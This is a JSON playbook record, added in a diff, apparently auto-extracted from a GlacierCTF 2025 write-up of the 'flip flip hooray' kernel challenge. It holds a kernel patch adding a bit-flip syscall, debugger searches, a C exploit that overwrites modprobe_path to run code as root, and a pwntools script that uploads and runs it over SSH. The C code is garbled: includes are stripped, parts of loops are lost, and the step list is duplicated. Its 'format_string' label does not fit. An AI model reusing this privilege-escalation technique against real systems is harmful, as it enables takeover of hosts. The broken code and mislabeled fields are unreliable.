@@ -1,0 +1,262 @@
+{
+  "id": "losfuzzys-glacierctf2025-writeups-8ee3f306ebd2",
+  "technique_id": "TECH-17A8D0091A1946A9",
+  "name": "flip flip hooray",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "format_string",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https",
+    "ssh"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "https://ecomaikgolf.com/posts/0017-glacierctf2025---flipfliphooray/ Flip Flip Hooray! is a pwn challlenge I authored in GlacierCTF 2025. Some hours before the CTF end it had 18 solves. \"Flip Flip Hooray!\" is a very simple kernel pwn involving the technique published by Google Project Zero on a recent blogpost. We are given a latest arm64 kernel with a new additional syscall, flipper: The syscall is used to flip one single bit. That is the only modification that has been done to the kernel. Knowing the location to flips_left, a player could achieve infinite bitflips. The problem is that theoretically this should not be possible. The challence circles arround the following blogpost by project zero. I recommend first reading this blogpost before continuing reading this writeup. I could try to re-explain it but I probably cannot do it better :) (and I am beyond fried) After we know the physm",
+  "concept": "https://ecomaikgolf.com/posts/0017-glacierctf2025---flipfliphooray/ Flip Flip Hooray! is a pwn challlenge I authored in GlacierCTF 2025. Some hours before the CTF end it had 18 solves. \"Flip Flip Hooray!\" is a very simple kernel pwn involving the technique published by Google Project Zero on a recent blogpost. We are given a latest arm64 kernel with a new additional syscall, flipper: The syscall is used to flip one single bit. That is the only modification that has been done to the kernel. Knowing the location to flips_left, a player could achieve infinite bitflips. The problem is that theoretically this should not be possible. The challence circles arround the following blogpost by project zero. I recommend first reading this blogpost before continuing reading this writeup. I could try to re-explain it but I probably cannot do it better :) (and I am beyond fried) After we know the physm",
+  "objective": "Reproduce the documented solution for flip flip hooray and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Documented command 1",
+    "Documented command 2",
+    "Documented command 3",
+    "Documented command 4"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "LosFuzzys/GlacierCTF2025_writeups",
+    "url": "https://github.com/LosFuzzys/GlacierCTF2025_writeups/blob/ee0cb9a353191591eb6ca5af1d81dcc05e15ab94/pwn/flip-flip-hooray/solution/WRITEUP.md",
+    "author": "LosFuzzys",
+    "license": "not stated",
+    "path": "pwn/flip-flip-hooray/solution/WRITEUP.md",
+    "commit": "ee0cb9a353191591eb6ca5af1d81dcc05e15ab94",
+    "retrieved_at": "2026-11-27T06:42:19.409745+00:00",
+    "content_sha256": "77f96563c345d14af1acbe388b60781b5e537edee5b6fa0814410c2bfb2bc068",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "1aba917570b6dce1b7d6442a354f34be69473e4d515d13c4fcdf0f12759b5d8c",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 3,
+      "passed": 3,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/LosFuzzys/GlacierCTF2025_writeups/blob/ee0cb9a353191591eb6ca5af1d81dcc05e15ab94/pwn/flip-flip-hooray/solution/WRITEUP.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/LosFuzzys/GlacierCTF2025_writeups/blob/ee0cb9a353191591eb6ca5af1d81dcc05e15ab94/pwn/flip-flip-hooray/solution/WRITEUP.md"
+  ],
+  "source_repository": "LosFuzzys/GlacierCTF2025_writeups",
+  "author": "LosFuzzys",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 3/3 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T06:42:19.409792+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "flip flip hooray",
+      "format_string",
+      "Unknown"
+    ],
+    "services": [
+      "https",
+      "ssh"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "documented-command-1",
+      "phase": "analysis",
+      "title": "Documented command 1",
+      "action": "Run the documented command 1 and inspect its output.\n\nDocumented artifact:\ndiff -Naru a/kernel/sys.c b/kernel/sys.c\n--- a/kernel/sys.c\t2025-11-02 14:18:05.000000000 +0100\n+++ b/kernel/sys.c\t2025-11-11 16:41:53.462622275 +0100\n@@ -2989,3 +2989,20 @@\n \treturn 0;\n }\n #endif /* CONFIG_COMPAT */\n+\n+SYSCALL_DEFINE2(flipper, void __user *, addr, __u8, bit)\n+{\n+    static u64 flips_left = 0xDEADBADC0DE00001;\n+\n+    if (bit >= 8)\n+      return -EINVAL;\n+    if (flips_left <= 0xDEADBADC0DE00000)\n+      return -EINVAL;\n+\n+    u8 *p = (u8 *)addr;\n+    *p ^= (1U << bit);\n+\n+    flips_left -= 1;\n+\n+    return 0;\n+}\ndiff -Naru a/scripts/syscall.tbl b/scripts/syscall.tbl\n--- a/scripts/syscall.tbl\t2025-11-02 14:18:05.000000000 +0100\n+++ b/scripts/syscall.tbl\t2025-11-11 16:41:54.870632757 +0100\n@@ -410,3 +410,4 @@\n 467\tcommon\topen_tree_attr\t\t\tsys_open_tree_attr\n 468\tcommon\tfile_getattr\t\t\tsys_file_getattr\n 469\tcommon\tfile_setattr\t\t\tsys_file_setattr\n+666\tcommon\tflipper     \t\t\tsys_flipper",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "diff",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-2",
+      "phase": "exploitation",
+      "title": "Documented command 2",
+      "action": "Run the documented command 2 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "pwndbg> search -t qword 0xDEADBADC0DE00001\nSearching for an 8-byte integer: b'\\x01\\x00\\xe0\\r\\xdc\\xba\\xad\\xde'\n[pt_ffffff8002040] 0xffffff8002381dc0 0xdeadbadc0de00001",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-3",
+      "phase": "exploitation",
+      "title": "Documented command 3",
+      "action": "Run the documented command 3 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "pwndbg> search -t string \"/sbin/modprobe\"\nSearching for string: b'/sbin/modprobe\\x00'\n[pt_ffffff8002040] 0xffffff80023fcbc0 '/sbin/modprobe'",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-4",
+      "phase": "exploitation",
+      "title": "Documented command 4",
+      "action": "Run the documented command 4 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#define _GNU_SOURCE\n#include \n#include \n#include \n#include \n#include \n#include \n#include \n#include \n#include \n\n#define BUG()                                                                  \\\n  do {                                                                         \\\n    fprintf(stderr, \"Error on %s:%d\\n\", __FILE__, __LINE__);                   \\\n    abort();                                                                   \\\n  } while (0)\n#define unlikely(x) __builtin_expect(!!(x), 0)\n#define BUG_ON(condition)                                                      \\\n  do {                                                                         \\\n    if (unlikely(condition))                                                   \\\n      BUG();                                                                   \\\n  } while (0)\n\n#ifndef __NR_flipper\n#define __NR_flipper 666\n#endif\n\n#define FLIPS_LEFT_ADDR      0xffffff8002381dc0\n#define MODPROBE_PATH_ADDR   0xffffff80023fcbc0\n#define MODPROBE_PATH        \"/sbin/modprobe\"\n#define EXPLOIT_PATH         \"/tmp/a\\00\"\n\nvoid flip(uintptr_t opt_addr, unsigned char bit) {\n    unsigned char *target_ptr = (unsigned char *)(uintptr_t)opt_addr;\n    printf(\"  flipper(%p,%d)\\n\", target_ptr, bit);\n    BUG_ON(syscall(__NR_flipper, (void*)target_ptr, (unsigned char)bit)  /tmp/a\");\n    system(\"chmod +x /tmp/a\");\n\n    printf(\"[+] Obtaining infinite bitflips at %p\\n\", (void *)FLIPS_LEFT_ADDR);\n    flip(FLIPS_LEFT_ADDR + 7, 0);\n\n    printf(\"[+] Overwriting modprobe with /tmp/a at %p\\n\", (void *)MODPROBE_PATH_ADDR);\n    size_t l = strlen(EXPLOIT_PATH) + 1;\n    for(size_t i = 0; i > j) & 0b1)\n                flip(MODPROBE_PATH_ADDR + i, j);\n        }\n    }\n\n    // Funnily enough while debugging I noticed this caused modprobe_path to run, so I take it\n    printf(\"[*] Forcing modprobe to be loaded\\n\");\n    printf(\"  yes | ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null user@127.0.0.1 -p 22 &>/dev/null\\n\");\n    system(\"yes | ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null user@127.0.0.1 -p 22 &>/dev/null\");\n\n    printf(\"[*] Reading /tmp/flag.txt\\n  \");\n    system(\"cat /tmp/flag.txt\");\n}\n\nint main(int argc, char **argv) {\n    setvbuf(stdin,  NULL, _IONBF, 0);\n    setvbuf(stdout, NULL, _IONBF, 0);\n    setvbuf(stderr, NULL, _IONBF, 0);\n    exploit();\n    return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-5",
+      "phase": "exploitation",
+      "title": "Documented command 5",
+      "action": "Run the documented command 5 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "tempdir = tempfile.TemporaryDirectory()\nport_instance = None\ndef parse_and_get_ssh(i):\n    global port_instance\n    i.sendlineafter(b\"Press [ENTER] to start the instance\", b\"\")\n\n    i.recvuntil(b\"<REDACTED_PRIVATE_KEY>\").decode()\n\n    log.success(f\"Got the key to connect:\\n{key}\")\n\n    i.recvuntil(b\"Connect with 'ssh -p\")\n    port_instance = i.recvline().decode().split()[0]\n\n    # probably can be simplified with privkey as str on ssh()\n    with open(f'{tempdir.name}/key', 'w') as f:\n        f.write(key)\n        f.write('\\n')\n    os.chmod(f\"{tempdir.name}/key\", 0o600)\n\n    # This is helpful to debug manually via ssh\n    log.success(f\"Got the connection info: ssh -p{port_instance}\" \\\n        f\" -i {tempdir.name}/key user@{host}\")\n\n    s = None\n    while s == None or not s.connected():\n        try:\n            s = ssh(timeout=5,\n                    user='user',\n                    host=host,\n                    port=int(port_instance),\n                    keyfile=f'{tempdir.name}/key',\n                    ignore_config=True\n            )\n        except Exception:\n            s = None\n\n        if s == None or not s.connected():\n            log.info(\"Challenge not ready yet, waiting...\")\n            sleep(5)\n\n    return s\n\nio = start()\n\npass_pow(io)\ns  = parse_and_get_ssh(io)\n\ns.upload(b\"./exploit-c\", b\"/tmp/exploit\")\nsh = s.shell('/bin/sh')\n\nsh.sendlineafter(b\"$\", b\"chmod +x /tmp/exploit\")\nsh.sendlineafter(b\"$\", b\"/tmp/exploit\")\n\nlog.info(\"Waiting 5 seconds...\")\nf = find_flag(sh.recvrepeat(5))\nsh.close()\ns.close()\nif f is not None:\n    log.success(f)\n    exit(0)\nelse:\n    # Remember to return nonzero if something failed\n    exit(1)",
+      "language": "py",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "documented-command-1",
+      "phase": "analysis",
+      "title": "Documented command 1",
+      "action": "Run the documented command 1 and inspect its output.\n\nDocumented artifact:\ndiff -Naru a/kernel/sys.c b/kernel/sys.c\n--- a/kernel/sys.c\t2025-11-02 14:18:05.000000000 +0100\n+++ b/kernel/sys.c\t2025-11-11 16:41:53.462622275 +0100\n@@ -2989,3 +2989,20 @@\n \treturn 0;\n }\n #endif /* CONFIG_COMPAT */\n+\n+SYSCALL_DEFINE2(flipper, void __user *, addr, __u8, bit)\n+{\n+    static u64 flips_left = 0xDEADBADC0DE00001;\n+\n+    if (bit >= 8)\n+      return -EINVAL;\n+    if (flips_left <= 0xDEADBADC0DE00000)\n+      return -EINVAL;\n+\n+    u8 *p = (u8 *)addr;\n+    *p ^= (1U << bit);\n+\n+    flips_left -= 1;\n+\n+    return 0;\n+}\ndiff -Naru a/scripts/syscall.tbl b/scripts/syscall.tbl\n--- a/scripts/syscall.tbl\t2025-11-02 14:18:05.000000000 +0100\n+++ b/scripts/syscall.tbl\t2025-11-11 16:41:54.870632757 +0100\n@@ -410,3 +410,4 @@\n 467\tcommon\topen_tree_attr\t\t\tsys_open_tree_attr\n 468\tcommon\tfile_getattr\t\t\tsys_file_getattr\n 469\tcommon\tfile_setattr\t\t\tsys_file_setattr\n+666\tcommon\tflipper     \t\t\tsys_flipper",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "diff",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-2",
+      "phase": "exploitation",
+      "title": "Documented command 2",
+      "action": "Run the documented command 2 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "pwndbg> search -t qword 0xDEADBADC0DE00001\nSearching for an 8-byte integer: b'\\x01\\x00\\xe0\\r\\xdc\\xba\\xad\\xde'\n[pt_ffffff8002040] 0xffffff8002381dc0 0xdeadbadc0de00001",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-3",
+      "phase": "exploitation",
+      "title": "Documented command 3",
+      "action": "Run the documented command 3 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "pwndbg> search -t string \"/sbin/modprobe\"\nSearching for string: b'/sbin/modprobe\\x00'\n[pt_ffffff8002040] 0xffffff80023fcbc0 '/sbin/modprobe'",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-4",
+      "phase": "exploitation",
+      "title": "Documented command 4",
+      "action": "Run the documented command 4 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#define _GNU_SOURCE\n#include \n#include \n#include \n#include \n#include \n#include \n#include \n#include \n#include \n\n#define BUG()                                                                  \\\n  do {                                                                         \\\n    fprintf(stderr, \"Error on %s:%d\\n\", __FILE__, __LINE__);                   \\\n    abort();                                                                   \\\n  } while (0)\n#define unlikely(x) __builtin_expect(!!(x), 0)\n#define BUG_ON(condition)                                                      \\\n  do {                                                                         \\\n    if (unlikely(condition))                                                   \\\n      BUG();                                                                   \\\n  } while (0)\n\n#ifndef __NR_flipper\n#define __NR_flipper 666\n#endif\n\n#define FLIPS_LEFT_ADDR      0xffffff8002381dc0\n#define MODPROBE_PATH_ADDR   0xffffff80023fcbc0\n#define MODPROBE_PATH        \"/sbin/modprobe\"\n#define EXPLOIT_PATH         \"/tmp/a\\00\"\n\nvoid flip(uintptr_t opt_addr, unsigned char bit) {\n    unsigned char *target_ptr = (unsigned char *)(uintptr_t)opt_addr;\n    printf(\"  flipper(%p,%d)\\n\", target_ptr, bit);\n    BUG_ON(syscall(__NR_flipper, (void*)target_ptr, (unsigned char)bit)  /tmp/a\");\n    system(\"chmod +x /tmp/a\");\n\n    printf(\"[+] Obtaining infinite bitflips at %p\\n\", (void *)FLIPS_LEFT_ADDR);\n    flip(FLIPS_LEFT_ADDR + 7, 0);\n\n    printf(\"[+] Overwriting modprobe with /tmp/a at %p\\n\", (void *)MODPROBE_PATH_ADDR);\n    size_t l = strlen(EXPLOIT_PATH) + 1;\n    for(size_t i = 0; i > j) & 0b1)\n                flip(MODPROBE_PATH_ADDR + i, j);\n        }\n    }\n\n    // Funnily enough while debugging I noticed this caused modprobe_path to run, so I take it\n    printf(\"[*] Forcing modprobe to be loaded\\n\");\n    printf(\"  yes | ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null user@127.0.0.1 -p 22 &>/dev/null\\n\");\n    system(\"yes | ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null user@127.0.0.1 -p 22 &>/dev/null\");\n\n    printf(\"[*] Reading /tmp/flag.txt\\n  \");\n    system(\"cat /tmp/flag.txt\");\n}\n\nint main(int argc, char **argv) {\n    setvbuf(stdin,  NULL, _IONBF, 0);\n    setvbuf(stdout, NULL, _IONBF, 0);\n    setvbuf(stderr, NULL, _IONBF, 0);\n    exploit();\n    return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-5",
+      "phase": "exploitation",
+      "title": "Documented command 5",
+      "action": "Run the documented command 5 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "tempdir = tempfile.TemporaryDirectory()\nport_instance = None\ndef parse_and_get_ssh(i):\n    global port_instance\n    i.sendlineafter(b\"Press [ENTER] to start the instance\", b\"\")\n\n    i.recvuntil(b\"<REDACTED_PRIVATE_KEY>\").decode()\n\n    log.success(f\"Got the key to connect:\\n{key}\")\n\n    i.recvuntil(b\"Connect with 'ssh -p\")\n    port_instance = i.recvline().decode().split()[0]\n\n    # probably can be simplified with privkey as str on ssh()\n    with open(f'{tempdir.name}/key', 'w') as f:\n        f.write(key)\n        f.write('\\n')\n    os.chmod(f\"{tempdir.name}/key\", 0o600)\n\n    # This is helpful to debug manually via ssh\n    log.success(f\"Got the connection info: ssh -p{port_instance}\" \\\n        f\" -i {tempdir.name}/key user@{host}\")\n\n    s = None\n    while s == None or not s.connected():\n        try:\n            s = ssh(timeout=5,\n                    user='user',\n                    host=host,\n                    port=int(port_instance),\n                    keyfile=f'{tempdir.name}/key',\n                    ignore_config=True\n            )\n        except Exception:\n            s = None\n\n        if s == None or not s.connected():\n            log.info(\"Challenge not ready yet, waiting...\")\n            sleep(5)\n\n    return s\n\nio = start()\n\npass_pow(io)\ns  = parse_and_get_ssh(io)\n\ns.upload(b\"./exploit-c\", b\"/tmp/exploit\")\nsh = s.shell('/bin/sh')\n\nsh.sendlineafter(b\"$\", b\"chmod +x /tmp/exploit\")\nsh.sendlineafter(b\"$\", b\"/tmp/exploit\")\n\nlog.info(\"Waiting 5 seconds...\")\nf = find_flag(sh.recvrepeat(5))\nsh.close()\ns.close()\nif f is not None:\n    log.success(f)\n    exit(0)\nelse:\n    # Remember to return nonzero if something failed\n    exit(1)",
+      "language": "py",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "gdb"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T06:42:20.660665+00:00",
+  "updated_at": "2026-11-27T06:42:20.660682+00:00"
+}
